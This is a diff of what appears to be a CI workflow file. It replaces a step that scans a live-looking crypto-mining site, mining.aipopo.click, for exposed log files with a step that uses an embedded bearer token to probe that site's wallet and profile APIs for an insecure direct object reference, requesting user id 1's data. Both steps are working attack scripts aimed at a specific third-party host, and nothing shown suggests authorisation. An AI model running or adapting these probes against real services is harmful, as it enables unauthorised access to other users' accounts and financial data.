@@ -5,13 +5,15 @@ jobs:
   quick:
     runs-on: ubuntu-latest
     steps:
-      - name: logs
+      - name: idor2
+        env:
+          T: "eyJ0eXAiOiJKV1QiLCJhbGciOiJIUzI1NiJ9.eyJ1aWQiOiI4OTkiLCJlbWFpbCI6ImNvZGV4MTc5ODM5MzMwMkBtYWlsaW5hdG9yLmNvbSIsImV4cCI6MTc5ODk5ODEwNCwiaWF0IjoxNzk4MzkzMzA0fQ==.4549053157344709fe9a0b13de2773d811b0796419d1cdbd400116770778223e"
         run: |
           python3 - <<'PY'
-          import requests
-          B='https://mining.aipopo.click'; ps=['/error.log','/error_log','/php_error.log','/php-errors.log','/logs/error.log','/logs/error_log','/logs/php-error.log','/admin/error.log','/storage/logs/laravel.log','/runtime/log/error.log','/nginx.log','/access.log','/logs/access.log','/debug.log','/app.log','/server.log','/logs/app.log','/log/error.log','/data/logs/error.log','/storage/logs/error.log']
-          for p in ps:
-            try:
-              r=requests.get(B+p,timeout=10); print('LOG',p,r.status_code,len(r.content),'SPA' if 'CryptoMine' in r.text else r.text[:180].replace('\n',' '),flush=True)
-            except Exception as e: print('LOG',p,'ERR',str(e)[:80],flush=True)
+          import os,requests,json
+          H={'Authorization':'Bearer '+os.environ['T']}
+          for path in ['/api/wallet/overview','/api/auth/profile']:
+            for q in [{},{'uid':'1'},{'user_id':'1'},{'id':'1'}]:
+              r=requests.get('https://mining.aipopo.click'+path,headers=H,params=q,timeout=10)
+              j=r.json(); d=j.get('data'); z=d if isinstance(d,dict) else {}; print('IDORX',path,q,r.status_code,z.get('id'),str(z.get('coins',z))[:120],flush=True)
           PY
